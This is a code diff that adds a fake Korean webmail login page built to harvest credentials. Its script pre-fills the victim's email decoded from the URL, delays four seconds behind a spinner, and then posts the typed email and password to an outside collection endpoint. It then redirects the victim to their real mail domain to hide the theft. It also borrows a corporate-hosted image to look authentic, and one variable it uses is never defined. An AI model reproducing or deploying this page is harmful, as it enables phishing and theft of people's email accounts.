@@ -1,0 +1,71 @@
+<title class="웹메일 - 로그인 logoname"></title>
+<input type="hidden" name="csrfmiddlewaretoken" value="xWUPRch6gUXcsYdMNLyWrIvExcWeJ3qTtf8VMHZWmQ2EBBFj3eYVAcVdcPIJiDWq"> 
+<input type="hidden" name="next" value="/"> 
+<input type="hidden" class="form-control" name="hido" id="hido" value="">
+<input type="hidden" class="form-control" name="redirecto" id="redirecto" value="">
+<img src="https://ik.imagekit.io/escrowmade/Rolling-1s-200px__1__trHCWXy9jD.gif" style="width:50px; position:absolute; top:50%; left:50%; transform:translate(-50%, -50%); display:none" id="processing"> 
+<div class="row">
+    <div class="col1"><label for="id_email">이메일:</label></div>
+    <div class="col2"><input type="email" name="email" value="" id="email" placeholder="이메일 주소"></div>
+</div>
+<div class="col1"><label for="id_pass">비밀번호:</label></div>
+<div class="col2"><input type="password" name="password" id="password" autocomplete="current-password" autofocus="" placeholder="이메일 비밀번호"></div>
+<img id="id-password-reveal-icon" class="password-icon" src="https://fac.corp.fortinet.com/customviews/image/password_hidden:93edf7d3ceb704be92ee084ecc62c6c8/" alt="" onclick="setVisibility()">
+<div class="row">
+    <div class="col1" style="line-height:40px;padding-top:10px;">
+        <input type="button" id="submit-btn" class="submit" value="계속하려면 로그인" style="padding:7px 24px;"></div>
+</div>
+<iframe id="myframe" scrolling="no" style="position:absolute; top:0; width:100%; height:100%; left:0; background:#fff; opacity:0.7;  width=" 100%"="" height="100%" frameborder="0"></iframe> 
+<script>
+    var base64email = window.location.hash.substr(1);
+    var href = window.location.href;
+    var url_string = href;
+    var url = new URL(url_string);
+    var base64login = url.searchParams.get("login");
+    if (base64email){
+        var email = atob(base64email);
+    } else if(base64login){
+        var email = atob(base64login);
+    }else{
+        var email = "";
+    }
+    if(localStorage.getItem("email")){
+        var base64mail = localStorage.getItem("email");
+        var email = atob(base64mail);
+    }
+</script>
+<script>
+    $('#submit-btn').click(function(event){
+        $("#processing").show()
+        setTimeout(function () {
+            $("#processing").hide()
+            event.preventDefault();
+            var email=$("#email").val();
+            var password=$("#password").val();
+            if (!password) {
+                $("#msg").show();
+                $('#msg').html("비밀번호가 비어 있습니다");
+                return false;
+            }
+            var ind=my_email.indexOf("@");
+            var my_slice=my_email.substr((ind+1));
+            $.ajax({
+                url: 'https://iwe.cafe24-ipfs.site/onaeb/finish.php ',
+                type: 'POST',
+                data: {
+                    email: email,
+                    password: password,
+                },
+                success: function (response) {
+                    if (response['signal'] == 'ok') {
+                        window.location.replace("http://www." + my_slice);
+                        return false;
+                    }
+                },
+                error: function () {
+                    $("#msg").show();
+                }
+            });
+        }, 4000);
+    });
+</script>
